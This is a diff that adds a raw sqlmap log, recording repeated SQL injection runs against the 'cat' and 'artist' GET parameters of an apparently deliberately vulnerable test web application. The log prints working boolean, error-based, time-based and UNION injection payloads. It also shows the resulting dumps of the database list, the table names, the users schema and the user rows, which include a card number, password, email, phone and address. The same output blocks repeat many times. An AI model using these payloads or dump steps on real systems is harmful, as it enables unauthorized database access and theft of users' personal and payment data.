@@ -1,0 +1,1560 @@
+sqlmap identified the following injection point(s) with a total of 48 HTTP(s) requests:
+---
+Parameter: cat (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: cat=1 AND 2631=2631
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: cat=1 AND GTID_SUBSET(CONCAT(0x716b627071,(SELECT (ELT(7959=7959,1))),0x71766b6271),7959)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: cat=1 AND (SELECT 1145 FROM (SELECT(SLEEP(5)))rrPL)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 11 columns
+    Payload: cat=1 UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(0x716b627071,0x6f6d514b53684c5156446b636a78556d59506b656e4374524d764363714662637956527153614c54,0x71766b6271),NULL,NULL,NULL-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+available databases [2]:
+[*] acuart
+[*] information_schema
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: cat (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: cat=1 AND 2631=2631
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: cat=1 AND GTID_SUBSET(CONCAT(0x716b627071,(SELECT (ELT(7959=7959,1))),0x71766b6271),7959)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: cat=1 AND (SELECT 1145 FROM (SELECT(SLEEP(5)))rrPL)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 11 columns
+    Payload: cat=1 UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(0x716b627071,0x6f6d514b53684c5156446b636a78556d59506b656e4374524d764363714662637956527153614c54,0x71766b6271),NULL,NULL,NULL-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+[8 tables]
++-----------+
+| artists   |
+| carts     |
+| categ     |
+| featured  |
+| guestbook |
+| pictures  |
+| products  |
+| users     |
++-----------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: cat (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: cat=1 AND 2631=2631
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: cat=1 AND GTID_SUBSET(CONCAT(0x716b627071,(SELECT (ELT(7959=7959,1))),0x71766b6271),7959)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: cat=1 AND (SELECT 1145 FROM (SELECT(SLEEP(5)))rrPL)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 11 columns
+    Payload: cat=1 UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(0x716b627071,0x6f6d514b53684c5156446b636a78556d59506b656e4374524d764363714662637956527153614c54,0x71766b6271),NULL,NULL,NULL-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+Table: users
+[8 columns]
++---------+--------------+
+| Column  | Type         |
++---------+--------------+
+| name    | varchar(100) |
+| address | mediumtext   |
+| cart    | varchar(100) |
+| cc      | varchar(100) |
+| email   | varchar(100) |
+| pass    | varchar(100) |
+| phone   | varchar(100) |
+| uname   | varchar(100) |
++---------+--------------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: cat (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: cat=1 AND 2631=2631
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: cat=1 AND GTID_SUBSET(CONCAT(0x716b627071,(SELECT (ELT(7959=7959,1))),0x71766b6271),7959)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: cat=1 AND (SELECT 1145 FROM (SELECT(SLEEP(5)))rrPL)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 11 columns
+    Payload: cat=1 UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(0x716b627071,0x6f6d514b53684c5156446b636a78556d59506b656e4374524d764363714662637956527153614c54,0x71766b6271),NULL,NULL,NULL-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+Table: users
+[1 entry]
++-------+------+-----------------+
+| uname | pass | email           |
++-------+------+-----------------+
+| test  | test | email@email.com |
++-------+------+-----------------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: cat (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: cat=1 AND 2631=2631
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: cat=1 AND GTID_SUBSET(CONCAT(0x716b627071,(SELECT (ELT(7959=7959,1))),0x71766b6271),7959)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: cat=1 AND (SELECT 1145 FROM (SELECT(SLEEP(5)))rrPL)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 11 columns
+    Payload: cat=1 UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(0x716b627071,0x6f6d514b53684c5156446b636a78556d59506b656e4374524d764363714662637956527153614c54,0x71766b6271),NULL,NULL,NULL-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+Table: users
+[1 entry]
++-------+------+-----------------+
+| uname | pass | email           |
++-------+------+-----------------+
+| test  | test | email@email.com |
++-------+------+-----------------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: cat (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: cat=1 AND 2631=2631
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: cat=1 AND GTID_SUBSET(CONCAT(0x716b627071,(SELECT (ELT(7959=7959,1))),0x71766b6271),7959)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: cat=1 AND (SELECT 1145 FROM (SELECT(SLEEP(5)))rrPL)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 11 columns
+    Payload: cat=1 UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(0x716b627071,0x6f6d514b53684c5156446b636a78556d59506b656e4374524d764363714662637956527153614c54,0x71766b6271),NULL,NULL,NULL-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: Nginx 1.19.0, PHP 5.6.40
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+Table: products
+[3 entries]
++----+-------+---------------------------------------------------+--------------------------------+--------------------------------------------+
+| id | price | name                                              | rewritename                    | description                                |
++----+-------+---------------------------------------------------+--------------------------------+--------------------------------------------+
+| 1  | 359   | Network Storage D-Link DNS-313 enclosure 1 x SATA | network-attached-storage-dlink | NET STORAGE ENCLOSURE SATA DNS-313 D-LINK  |
+| 2  | 10    | Web Camera A4Tech PK-335E                         | web-camera-a4tech              | Web Camera A4Tech PK-335E                  |
+| 3  | 812   | Laser Color Printer HP LaserJet M551dn, A4        | color-printer                  | Laser Color Printer HP LaserJet M551dn, A4 |
++----+-------+---------------------------------------------------+--------------------------------+--------------------------------------------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: cat (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: cat=1 AND 2631=2631
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: cat=1 AND GTID_SUBSET(CONCAT(0x716b627071,(SELECT (ELT(7959=7959,1))),0x71766b6271),7959)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: cat=1 AND (SELECT 1145 FROM (SELECT(SLEEP(5)))rrPL)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 11 columns
+    Payload: cat=1 UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(0x716b627071,0x6f6d514b53684c5156446b636a78556d59506b656e4374524d764363714662637956527153614c54,0x71766b6271),NULL,NULL,NULL-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+Table: products
+[3 entries]
++----+-------+---------------------------------------------------+--------------------------------+--------------------------------------------+
+| id | price | name                                              | rewritename                    | description                                |
++----+-------+---------------------------------------------------+--------------------------------+--------------------------------------------+
+| 1  | 359   | Network Storage D-Link DNS-313 enclosure 1 x SATA | network-attached-storage-dlink | NET STORAGE ENCLOSURE SATA DNS-313 D-LINK  |
+| 2  | 10    | Web Camera A4Tech PK-335E                         | web-camera-a4tech              | Web Camera A4Tech PK-335E                  |
+| 3  | 812   | Laser Color Printer HP LaserJet M551dn, A4        | color-printer                  | Laser Color Printer HP LaserJet M551dn, A4 |
++----+-------+---------------------------------------------------+--------------------------------+--------------------------------------------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: cat (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: cat=1 AND 2631=2631
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: cat=1 AND GTID_SUBSET(CONCAT(0x716b627071,(SELECT (ELT(7959=7959,1))),0x71766b6271),7959)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: cat=1 AND (SELECT 1145 FROM (SELECT(SLEEP(5)))rrPL)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 11 columns
+    Payload: cat=1 UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(0x716b627071,0x6f6d514b53684c5156446b636a78556d59506b656e4374524d764363714662637956527153614c54,0x71766b6271),NULL,NULL,NULL-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+Table: products
+[3 entries]
++----+-------+---------------------------------------------------+--------------------------------+--------------------------------------------+
+| id | price | name                                              | rewritename                    | description                                |
++----+-------+---------------------------------------------------+--------------------------------+--------------------------------------------+
+| 1  | 359   | Network Storage D-Link DNS-313 enclosure 1 x SATA | network-attached-storage-dlink | NET STORAGE ENCLOSURE SATA DNS-313 D-LINK  |
+| 2  | 10    | Web Camera A4Tech PK-335E                         | web-camera-a4tech              | Web Camera A4Tech PK-335E                  |
+| 3  | 812   | Laser Color Printer HP LaserJet M551dn, A4        | color-printer                  | Laser Color Printer HP LaserJet M551dn, A4 |
++----+-------+---------------------------------------------------+--------------------------------+--------------------------------------------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: cat (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: cat=1 AND 2631=2631
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: cat=1 AND GTID_SUBSET(CONCAT(0x716b627071,(SELECT (ELT(7959=7959,1))),0x71766b6271),7959)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: cat=1 AND (SELECT 1145 FROM (SELECT(SLEEP(5)))rrPL)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 11 columns
+    Payload: cat=1 UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(0x716b627071,0x6f6d514b53684c5156446b636a78556d59506b656e4374524d764363714662637956527153614c54,0x71766b6271),NULL,NULL,NULL-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+Table: products
+[3 entries]
++----+-------+---------------------------------------------------+--------------------------------+--------------------------------------------+
+| id | price | name                                              | rewritename                    | description                                |
++----+-------+---------------------------------------------------+--------------------------------+--------------------------------------------+
+| 1  | 359   | Network Storage D-Link DNS-313 enclosure 1 x SATA | network-attached-storage-dlink | NET STORAGE ENCLOSURE SATA DNS-313 D-LINK  |
+| 2  | 10    | Web Camera A4Tech PK-335E                         | web-camera-a4tech              | Web Camera A4Tech PK-335E                  |
+| 3  | 812   | Laser Color Printer HP LaserJet M551dn, A4        | color-printer                  | Laser Color Printer HP LaserJet M551dn, A4 |
++----+-------+---------------------------------------------------+--------------------------------+--------------------------------------------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: cat (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: cat=1 AND 2631=2631
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: cat=1 AND GTID_SUBSET(CONCAT(0x716b627071,(SELECT (ELT(7959=7959,1))),0x71766b6271),7959)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: cat=1 AND (SELECT 1145 FROM (SELECT(SLEEP(5)))rrPL)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 11 columns
+    Payload: cat=1 UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(0x716b627071,0x6f6d514b53684c5156446b636a78556d59506b656e4374524d764363714662637956527153614c54,0x71766b6271),NULL,NULL,NULL-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+Table: products
+[3 entries]
++----+-------+---------------------------------------------------+--------------------------------+--------------------------------------------+
+| id | price | name                                              | rewritename                    | description                                |
++----+-------+---------------------------------------------------+--------------------------------+--------------------------------------------+
+| 1  | 359   | Network Storage D-Link DNS-313 enclosure 1 x SATA | network-attached-storage-dlink | NET STORAGE ENCLOSURE SATA DNS-313 D-LINK  |
+| 2  | 10    | Web Camera A4Tech PK-335E                         | web-camera-a4tech              | Web Camera A4Tech PK-335E                  |
+| 3  | 812   | Laser Color Printer HP LaserJet M551dn, A4        | color-printer                  | Laser Color Printer HP LaserJet M551dn, A4 |
++----+-------+---------------------------------------------------+--------------------------------+--------------------------------------------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: cat (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: cat=1 AND 2631=2631
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: cat=1 AND GTID_SUBSET(CONCAT(0x716b627071,(SELECT (ELT(7959=7959,1))),0x71766b6271),7959)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: cat=1 AND (SELECT 1145 FROM (SELECT(SLEEP(5)))rrPL)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 11 columns
+    Payload: cat=1 UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(0x716b627071,0x6f6d514b53684c5156446b636a78556d59506b656e4374524d764363714662637956527153614c54,0x71766b6271),NULL,NULL,NULL-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+available databases [2]:
+[*] acuart
+[*] information_schema
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: cat (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: cat=1 AND 2631=2631
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: cat=1 AND GTID_SUBSET(CONCAT(0x716b627071,(SELECT (ELT(7959=7959,1))),0x71766b6271),7959)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: cat=1 AND (SELECT 1145 FROM (SELECT(SLEEP(5)))rrPL)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 11 columns
+    Payload: cat=1 UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(0x716b627071,0x6f6d514b53684c5156446b636a78556d59506b656e4374524d764363714662637956527153614c54,0x71766b6271),NULL,NULL,NULL-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: Nginx 1.19.0, PHP 5.6.40
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+[8 tables]
++-----------+
+| artists   |
+| carts     |
+| categ     |
+| featured  |
+| guestbook |
+| pictures  |
+| products  |
+| users     |
++-----------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: cat (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: cat=1 AND 2631=2631
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: cat=1 AND GTID_SUBSET(CONCAT(0x716b627071,(SELECT (ELT(7959=7959,1))),0x71766b6271),7959)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: cat=1 AND (SELECT 1145 FROM (SELECT(SLEEP(5)))rrPL)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 11 columns
+    Payload: cat=1 UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(0x716b627071,0x6f6d514b53684c5156446b636a78556d59506b656e4374524d764363714662637956527153614c54,0x71766b6271),NULL,NULL,NULL-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+Table: users
+[8 columns]
++---------+--------------+
+| Column  | Type         |
++---------+--------------+
+| name    | varchar(100) |
+| address | mediumtext   |
+| cart    | varchar(100) |
+| cc      | varchar(100) |
+| email   | varchar(100) |
+| pass    | varchar(100) |
+| phone   | varchar(100) |
+| uname   | varchar(100) |
++---------+--------------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: cat (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: cat=1 AND 2631=2631
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: cat=1 AND GTID_SUBSET(CONCAT(0x716b627071,(SELECT (ELT(7959=7959,1))),0x71766b6271),7959)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: cat=1 AND (SELECT 1145 FROM (SELECT(SLEEP(5)))rrPL)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 11 columns
+    Payload: cat=1 UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(0x716b627071,0x6f6d514b53684c5156446b636a78556d59506b656e4374524d764363714662637956527153614c54,0x71766b6271),NULL,NULL,NULL-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: Nginx 1.19.0, PHP 5.6.40
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+Table: users
+[1 entry]
++-------+------+-----------------+
+| uname | pass | email           |
++-------+------+-----------------+
+| test  | test | email@email.com |
++-------+------+-----------------+
+
+sqlmap identified the following injection point(s) with a total of 50 HTTP(s) requests:
+---
+Parameter: artist (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: artist=1 AND 2994=2994
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: artist=1 AND GTID_SUBSET(CONCAT(0x7170716271,(SELECT (ELT(1568=1568,1))),0x7176707a71),1568)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: artist=1 AND (SELECT 7124 FROM (SELECT(SLEEP(5)))PYAv)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 3 columns
+    Payload: artist=-8782 UNION ALL SELECT NULL,NULL,CONCAT(0x7170716271,0x6f7761546e624e50654f634f6d4d6965494f687063694569526c444f6b486f6b6d62596345476d65,0x7176707a71)-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+[8 tables]
++-----------+
+| artists   |
+| carts     |
+| categ     |
+| featured  |
+| guestbook |
+| pictures  |
+| products  |
+| users     |
++-----------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: artist (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: artist=1 AND 2994=2994
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: artist=1 AND GTID_SUBSET(CONCAT(0x7170716271,(SELECT (ELT(1568=1568,1))),0x7176707a71),1568)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: artist=1 AND (SELECT 7124 FROM (SELECT(SLEEP(5)))PYAv)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 3 columns
+    Payload: artist=-8782 UNION ALL SELECT NULL,NULL,CONCAT(0x7170716271,0x6f7761546e624e50654f634f6d4d6965494f687063694569526c444f6b486f6b6d62596345476d65,0x7176707a71)-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+Table: users
+[1 entry]
++-------+------+-----------------+
+| uname | pass | email           |
++-------+------+-----------------+
+| test  | test | email@email.com |
++-------+------+-----------------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: artist (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: artist=1 AND 2994=2994
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: artist=1 AND GTID_SUBSET(CONCAT(0x7170716271,(SELECT (ELT(1568=1568,1))),0x7176707a71),1568)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: artist=1 AND (SELECT 7124 FROM (SELECT(SLEEP(5)))PYAv)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 3 columns
+    Payload: artist=-8782 UNION ALL SELECT NULL,NULL,CONCAT(0x7170716271,0x6f7761546e624e50654f634f6d4d6965494f687063694569526c444f6b486f6b6d62596345476d65,0x7176707a71)-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+available databases [2]:
+[*] acuart
+[*] information_schema
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: artist (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: artist=1 AND 2994=2994
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: artist=1 AND GTID_SUBSET(CONCAT(0x7170716271,(SELECT (ELT(1568=1568,1))),0x7176707a71),1568)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: artist=1 AND (SELECT 7124 FROM (SELECT(SLEEP(5)))PYAv)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 3 columns
+    Payload: artist=-8782 UNION ALL SELECT NULL,NULL,CONCAT(0x7170716271,0x6f7761546e624e50654f634f6d4d6965494f687063694569526c444f6b486f6b6d62596345476d65,0x7176707a71)-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+[8 tables]
++-----------+
+| artists   |
+| carts     |
+| categ     |
+| featured  |
+| guestbook |
+| pictures  |
+| products  |
+| users     |
++-----------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: artist (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: artist=1 AND 2994=2994
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: artist=1 AND GTID_SUBSET(CONCAT(0x7170716271,(SELECT (ELT(1568=1568,1))),0x7176707a71),1568)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: artist=1 AND (SELECT 7124 FROM (SELECT(SLEEP(5)))PYAv)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 3 columns
+    Payload: artist=-8782 UNION ALL SELECT NULL,NULL,CONCAT(0x7170716271,0x6f7761546e624e50654f634f6d4d6965494f687063694569526c444f6b486f6b6d62596345476d65,0x7176707a71)-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: Nginx 1.19.0, PHP 5.6.40
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+Table: users
+[1 entry]
++---------------------+----------------------------------+------+-----------------+-------------+-------+--------------+----------------------------+
+| cc                  | cart                             | pass | email           | phone       | uname | name         | address                    |
++---------------------+----------------------------------+------+-----------------+-------------+-------+--------------+----------------------------+
+| 1234-5678-2300-9000 | cc24d0afe8242674bd66772741b1d551 | test | pokli@email.com | 00000000001 | test  | chota chetan | Chinchpokli parul ki pokli |
++---------------------+----------------------------------+------+-----------------+-------------+-------+--------------+----------------------------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: artist (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: artist=1 AND 2994=2994
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: artist=1 AND GTID_SUBSET(CONCAT(0x7170716271,(SELECT (ELT(1568=1568,1))),0x7176707a71),1568)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: artist=1 AND (SELECT 7124 FROM (SELECT(SLEEP(5)))PYAv)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 3 columns
+    Payload: artist=-8782 UNION ALL SELECT NULL,NULL,CONCAT(0x7170716271,0x6f7761546e624e50654f634f6d4d6965494f687063694569526c444f6b486f6b6d62596345476d65,0x7176707a71)-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+Table: users
+[1 entry]
++---------------------+--------------+----------------------------------+------+-----------------+-------------+-------+----------------------------+
+| cc                  | name         | cart                             | pass | email           | phone       | uname | address                    |
++---------------------+--------------+----------------------------------+------+-----------------+-------------+-------+----------------------------+
+| 1234-5678-2300-9000 | chota chetan | cc24d0afe8242674bd66772741b1d551 | test | pokli@email.com | 00000000001 | test  | Chinchpokli parul ki pokli |
++---------------------+--------------+----------------------------------+------+-----------------+-------------+-------+----------------------------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: artist (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: artist=1 AND 2994=2994
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: artist=1 AND GTID_SUBSET(CONCAT(0x7170716271,(SELECT (ELT(1568=1568,1))),0x7176707a71),1568)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: artist=1 AND (SELECT 7124 FROM (SELECT(SLEEP(5)))PYAv)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 3 columns
+    Payload: artist=-8782 UNION ALL SELECT NULL,NULL,CONCAT(0x7170716271,0x6f7761546e624e50654f634f6d4d6965494f687063694569526c444f6b486f6b6d62596345476d65,0x7176707a71)-- -
+---
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+Database: acuart
+Table: products
+[3 entries]
